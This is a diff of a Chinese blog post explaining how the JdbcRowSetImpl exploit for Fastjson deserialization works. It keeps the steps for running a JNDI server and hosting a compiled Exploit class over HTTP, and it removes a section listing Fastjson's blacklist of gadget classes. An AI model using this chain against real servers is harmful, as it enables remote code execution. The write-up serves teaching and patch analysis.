@@ -1,16 +1,7 @@
-# 前言
 
-前几天护网杯比赛中，有一题关于Fastjson反序列化。有人在问为什么没有利用成功，而且比赛结束后的writeup也是用的`JdbcRowSetImpl`EXP，所以简单看看原因。
-
-<img src="https://joychou-blog.oss-cn-hangzhou.aliyuncs.com/usr/uploads/2018/10/4088994821.png">
-
-# 利用
-
-写了一份fastjson反序列化漏洞的[漏洞代码](https://github.com/JoyChou93/java-sec-code/blob/master/src/main/java/org/joychou/RMI/Fastjson.java)，简单描述下如何利用。
 
 ## JdbcRowSetImpl
 
-先说针对`JdbcRowSetImpl`的漏洞利用。
 
 post提交：
 
@@ -73,11 +64,13 @@ public class Exploit {
     javac JNDIServer.java
     java JNDIServer
     ```
+
 2. 编译要执行的命令，并且提供一个Web接口
     ```
     javac Exploit.java
     python -m SimpleHTTPServer 8888
     ```
+
 3. 提交POST的EXP，Content-Type设置为`Content-Type: application/json`
 
 
@@ -152,49 +145,10 @@ Google后，发现是Java版本不兼容导致的问题。所以我在编译JNDI
 - Java 1.7的写的Fastjson漏洞，JNDIServer和Exploit的编译也需要Java 1.7编译。同理，1.8也一样。
 
 
-### 官方修复
-
-在Fastjson 1.2.25版本修复了漏洞，EXP给出的异常信息：
-```
-com.alibaba.fastjson.JSONException: autoType is not support. com.sun.rowset.JdbcRowSetImpl
-```
-
-跟踪代码发现在1.2.25版本进行了黑名单类的检测。
-
-![deny.png][2]
-
-黑名单如下，所以EXP被拦截。因为EXP的类`com.sun.rowset.JdbcRowSetImpl`是以`com.sun`字符串开始。
-
-```
-bsh
-com.mchange
-com.sun.
-java.lang.Thread
-java.net.Socket
-java.rmi
-javax.xml
-org.apache.bcel
-org.apache.commons.beanutils
-org.apache.commons.collections.Transformer
-org.apache.commons.collections.functors
-org.apache.commons.collections4.comparators
-org.apache.commons.fileupload
-org.apache.myfaces.context.servlet
-org.apache.tomcat
-org.apache.wicket.util
-org.codehaus.groovy.runtime
-org.hibernate
-org.jboss
-org.mozilla.javascript
-org.python.core
-org.springframework
-```
-
-不过网上还是有很多绕过方法。
 
 
 
-# Reference
+## Reference
 
 https://blog.csdn.net/liupeifeng3514/article/details/78998127
 
